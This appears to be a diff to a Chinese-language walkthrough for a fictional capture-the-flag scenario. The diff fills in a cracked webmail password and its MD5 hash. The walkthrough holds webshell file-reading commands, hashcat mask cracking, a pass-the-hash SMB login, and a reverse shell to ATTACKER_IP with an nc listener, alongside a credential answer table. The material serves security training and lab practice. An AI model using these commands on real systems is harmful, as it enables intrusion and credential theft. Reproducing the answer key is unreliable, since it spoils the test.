@@ -47,7 +47,7 @@ curl "http://TARGET:8080/uploads/shell.phar?c=cat+/var/backups/roster/reyes_scra
 curl "http://TARGET:8080/uploads/shell.phar?c=cat+/opt/webmail/webmail.py"
 ```
 
-### 2. 破解 webmail 密碼：`sysadmin` / `@PW@`
+### 2. 破解 webmail 密碼：`sysadmin` / `B2-4301-70122611`
 
 **會合點：缺一半都過不去。** 推理這一半只用瀏覽器就能完成。登入卡的格式：工單 SUP-3266 裡一張 Records 的卡印著 `B4-4120-` 加八個數字，對照通訊錄（Records 在 Building 4，分機 4120）就知道是「大樓-分機-八位隨機數字」。`todo.txt` 說 `sysadmin` 是開給服務台共用的帳號、還在用當初那張卡；服務台在 Building 2，分機 4301。所以密碼是 `B2-4301-` 加八個數字。技術這一半是上一步 webshell 讀到的 digest。只有 digest 時，密碼不在任何字典檔裡；只有格式時，還有一億種可能，在登入頁一個個試並不實際。`accounts.txt`（按名字取得）也說 `sysadmin` 沒輪替過，`devuser`、`deploy` 是死線索。
 
@@ -55,7 +55,7 @@ curl "http://TARGET:8080/uploads/shell.phar?c=cat+/opt/webmail/webmail.py"
 
 ```python
 USERS = {
-    "sysadmin": "@MD5@",   # unsalted md5
+    "sysadmin": "5c7da212ccd2405e03e3857b5223e504",   # unsalted md5
     "devuser":  "09c22362404c714872bd726ab42a6bef",   # 已輪替，死線索
 }
 # 登入檢查：md5(pw) == digest
@@ -64,20 +64,20 @@ USERS = {
 用推出來的格式做 mask 破解（MD5 = mode 0，幾秒到幾十秒）：
 
 ```bash
-echo @MD5@ > h.txt
+echo 5c7da212ccd2405e03e3857b5223e504 > h.txt
 hashcat -m 0 -a 3 h.txt 'B2-4301-?d?d?d?d?d?d?d?d'
 # 或 john --format=raw-md5 --mask='B2-4301-?d?d?d?d?d?d?d?d' h.txt
-# @MD5@:@PW@
+# 5c7da212ccd2405e03e3857b5223e504:B2-4301-70122611
 ```
 
-結果 `sysadmin / @PW@`。這組**只開 webmail**——各主機密碼不再重用（舊版那套「`admin123` 到處通」已經拆開）。`devuser` 那個 digest 用不到（帳號已輪替），別浪費時間。
+結果 `sysadmin / B2-4301-70122611`。這組**只開 webmail**——各主機密碼不再重用（舊版那套「`admin123` 到處通」已經拆開）。`devuser` 那個 digest 用不到（帳號已輪替），別浪費時間。
 
 信件內容在 `/opt/webmail/content.py`，只有 `webmail` 這個系統帳號讀得到，`www-data` 會得到 Permission denied，所以沒有不破密碼就讀信的捷徑。
 
 ### 3. Webmail 登入
 
 ```bash
-curl -c cookie.txt -X POST "http://TARGET:8025/login" --data "user=sysadmin&pass=@PW@"
+curl -c cookie.txt -X POST "http://TARGET:8025/login" --data "user=sysadmin&pass=B2-4301-70122611"
 curl -b cookie.txt "http://TARGET:8025/inbox"
 ```
 
@@ -86,7 +86,7 @@ curl -b cookie.txt "http://TARGET:8025/inbox"
 沒有 `/debug` 環境變數洩漏可以抄捷徑，也沒有繞過登入直接讀信箱的路——讀信箱唯一的路就是上面推出來的密碼。
 
 33 封信裡 7 封跟劇情有關，關鍵的幾封：
-- **"LEDGER Terminal Access"**：先給一個死線索帳號 `svc-relay / R3lay!Access9`（信裡自己就說「不存在、別找」），但同一封信接著給出真正可用的一組——SYS-4419 把 gateway 的 SSH 認證跟 ROSTER 拆開之後，RELAY 上共用的值班登入被重設成 `sysadmin / Ldgr-Duty#4471`（跟 webmail 的 `@PW@` 不是同一組）。這是進 RELAY 的鑰匙。
+- **"LEDGER Terminal Access"**：先給一個死線索帳號 `svc-relay / R3lay!Access9`（信裡自己就說「不存在、別找」），但同一封信接著給出真正可用的一組——SYS-4419 把 gateway 的 SSH 認證跟 ROSTER 拆開之後，RELAY 上共用的值班登入被重設成 `sysadmin / Ldgr-Duty#4471`（跟 webmail 的 `B2-4301-70122611` 不是同一組）。這是進 RELAY 的鑰匙。
 - `root/S3cretDB!2024`（LEDGER sandbox DB，跟後面 RELAY 的 MariaDB root 密碼互相印證）
 - 巢狀引言的多部門工單串，N. Okafor（Records，temp. migration support）當下就抱怨過 `transfer_ref` 對不起來、被上級用「已知的 migration artifact」打發——這是 N. Okafor 這個名字第一次出現在玩家眼前，也是 LONGSHORE 身分鏈的第一環（見下方附錄）。
 - 兩封殖民地行政單位（Dumont / Brandt）分別追問 Okafor、Wren 案子的公文，都被 Records 用幾乎一樣的公式化語言打發，且都提到「不是第一次問了」。
@@ -109,7 +109,7 @@ FRONTIER shell 只是一次性 webshell，要先升級成互動式 shell 才能�
 curl "http://TARGET:8080/uploads/shell.phar?c=bash+-c+'bash+-i+>%26+/dev/tcp/ATTACKER_IP/4444+0>%261'"
 # 攻擊機這邊先起 listener：nc -lvnp 4444
 python3 -c 'import pty; pty.spawn("/bin/bash")'   # 升級成真正的 TTY，否則 ssh 密碼提示打不進去
-ssh sysadmin@172.20.1.12   # 密碼 Ldgr-Duty#4471（webmail 收件匣 SYS-4419 那封信給的，不是 webmail 的 @PW@）
+ssh sysadmin@172.20.1.12   # 密碼 Ldgr-Duty#4471（webmail 收件匣 SYS-4419 那封信給的，不是 webmail 的 B2-4301-70122611）
 ```
 
 relay 沒有映射任何 host port，但跟 frontier 在同一個 dmz 網段（172.20.1.0/24），container 間互通，不需要額外設定。
@@ -165,7 +165,7 @@ hashcat -m 1000 -a 0 nt.txt rockyou.txt      # 094a...:microfilm
 smbclient //cairn.internal/confidential -U 'sysadmin%094a00b344f30bd97254e4626887f893' --pw-nt-hash ...
 ```
 
-這組 SMB 密碼（`microfilm`）跟 webmail（`@PW@`）、RELAY SSH（`Ldgr-Duty#4471`）三者各不相同——各主機一組，不能靠重用跳步。
+這組 SMB 密碼（`microfilm`）跟 webmail（`B2-4301-70122611`）、RELAY SSH（`Ldgr-Duty#4471`）三者各不相同——各主機一組，不能靠重用跳步。
 
 `system_migration_log` 裡還有一筆 2540 年 Records Compliance Office 的正式結案回應：「查過了，是批次匯入的假影，沒有異常」。
 
@@ -424,7 +424,7 @@ cat /root/cairn_disposition_review.txt
 
 | 帳密 | 用途 | 發現管道 |
 |---|---|---|
-| `sysadmin` / `@PW@` | webmail 登入（僅此） | 上傳 `.phar` 拿 webshell → `cat /opt/webmail/webmail.py` 取得無鹽 MD5 `@MD5@` → 從工單、待辦筆記與通訊錄推出 `B2-4301-` 加八位數字 → `hashcat -m 0 -a 3` 破出。 |
+| `sysadmin` / `B2-4301-70122611` | webmail 登入（僅此） | 上傳 `.phar` 拿 webshell → `cat /opt/webmail/webmail.py` 取得無鹽 MD5 `5c7da212ccd2405e03e3857b5223e504` → 從工單、待辦筆記與通訊錄推出 `B2-4301-` 加八位數字 → `hashcat -m 0 -a 3` 破出。 |
 | `sysadmin` / `Ldgr-Duty#4471` | relay SSH | frontier webmail 收件匣 "LEDGER Terminal Access"（SYS-4419）那封信 |
 | `root` / `S3cretDB!2024` | relay MariaDB | frontier webmail 收件匣另一封；跟 relay `service_accounts` 互相印證 |
 | `backup` / `bkp_9Vq2-Lr7Tz` | relay 「Gateway Maintenance SSH」（獨立的次要路徑） | relay MariaDB `service_accounts` 表（明文） |
